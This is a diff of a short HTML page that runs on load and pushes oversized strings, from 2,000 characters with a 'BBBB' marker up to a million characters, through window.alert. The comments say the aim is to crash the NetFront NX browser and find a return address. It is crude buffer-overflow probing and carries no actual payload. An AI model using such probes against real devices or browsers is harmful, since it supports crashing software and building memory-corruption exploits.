@@ -1,23 +1,24 @@
 <!DOCTYPE html>
-<html>
-<body style="background:#000;color:#0f0;font-family:monospace;">
-    <div id="log">Preparing Offset Hammer...</div>
+<html style="background:#000;color:#f00;font-family:monospace;">
+<body>
+    <div id="log">SLEDGEHAMMER ENGAGED...</div>
     <script>
         const log = (m) => document.getElementById('log').innerHTML += `<br>> ${m}`;
         
         async function hammer() {
-            log('Targeting 1900-2100 byte range...');
-            // We create a "padding" of 2000 bytes, then 4 bytes of 'B's
-            // If the crash happens at 'B', we have found the Return Address.
-            let padding = "A".repeat(2000);
-            let target = "B" * 4; // This is our "marker"
-            let payload = padding + "BBBB"; 
+            // We are going to push 100K, 500K, then 1 Million characters
+            const levels = [100000, 500000, 1000000]; 
             
-            log('Slamming payload into NetFront NX...');
-            try {
-                window.alert(payload);
-            } catch(e) {
-                log('Error: ' + e.message);
+            for (let size of levels) {
+                log(`Attempting ${size} byte overflow...`);
+                try {
+                    let payload = "A".repeat(size);
+                    window.alert(payload); 
+                } catch(e) {
+                    log(`Level ${size} failed: ${e.message}`);
+                }
+                // Small delay to prevent the browser from optimizing the loop away
+                await new Promise(r => setTimeout(r, 500));
             }
         }
         window.onload = hammer;
